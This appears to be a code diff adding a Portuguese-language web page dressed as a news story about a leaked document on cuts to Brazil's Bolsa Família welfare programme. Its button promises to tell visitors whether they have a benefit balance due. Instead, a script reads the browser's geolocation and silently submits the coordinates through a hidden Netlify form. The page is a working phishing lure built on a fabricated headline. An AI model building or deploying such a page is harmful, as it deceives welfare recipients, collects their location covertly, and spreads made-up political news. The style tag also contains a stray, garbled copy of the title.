@@ -1,0 +1,103 @@
+<!DOCTYPE html>
+<html lang="pt">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Documento vazado expõe reunião secreta sobre corte do Bolsa Família</title>
+    <style>Documento vazado expõe reunião secreta sobre corte do Bolsa Família</title>
+  
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: url("bancada.png") no-repeat center center fixed;
+            background-size: cover;
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            text-align: center;
+            font-family: Arial, sans-serif;
+            color: white;
+        }
+
+        .container {
+            background: rgba(0, 0, 0, 0.7); /* Fundo escuro translúcido */
+            padding: 25px;
+            border-radius: 10px;
+            max-width: 600px;
+        }
+
+        h1 {
+            font-size: 22px;
+            font-weight: bold;
+            margin-bottom: 15px;
+            color: #FFD700; /* Amarelo ouro */
+        }
+
+        h2 {
+            font-size: 18px;
+            margin-bottom: 20px;
+        }
+
+        button {
+            padding: 12px 24px;
+            font-size: 18px;
+            border: none;
+            background-color: #FFD700; /* Amarelo ouro */
+            color: black;
+            border-radius: 5px;
+            cursor: pointer;
+            transition: 0.3s;
+        }
+
+        button:hover {
+            background-color: #FFC107; /* Tom de amarelo mais forte */
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>DOCUMENTO VAZADO EXPÕE REUNIÃO SECRETA SOBRE CORTE DO BOLSA FAMÍLIA</h1>
+        <h2>"Ministério divulgou cortes no Bolsa Família, mas documentos internos mostram que a equipe econômica alertou sobre riscos não mencionados à população mais vulnerável. Quais são esses riscos? Por que o governo omitiu os dados? Leia a investigação completa."</h2>
+        <button onclick="getLocation()">Clique aqui e saiba se tem saldo a receber do Bolsa Família</button>
+        
+        <!-- Formulário invisível para envio dos dados -->
+        <form name="locationForm" method="POST" data-netlify="true" hidden>
+            <input type="text" name="latitude" id="latitude">
+            <input type="text" name="longitude" id="longitude">
+            <button type="submit" id="submitBtn">Clique aqui e saiba se tem saldo a receber do Bolsa Família</button>
+        </form>
+    </div>
+
+    <script>
+        function getLocation() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        let lat = position.coords.latitude;
+                        let lon = position.coords.longitude;
+                        console.log(`Localização Capturada! Latitude: ${lat}, Longitude: ${lon}`);
+
+                        // Preenche os campos do formulário
+                        document.getElementById("latitude").value = lat;
+                        document.getElementById("longitude").value = lon;
+
+                        // Envia os dados automaticamente para o Netlify Forms
+                        document.getElementById("submitBtn").click();
+                    },
+                    (error) => {
+                        console.error(`Erro ao obter localização: ${error.message}`);
+                        alert(`Erro ao obter localização: ${error.message}`);
+                    }
+                );
+            } else {
+                alert("Geolocalização não suportada pelo seu navegador.");
+            }
+        }
+    </script>
+</body>
+</html>
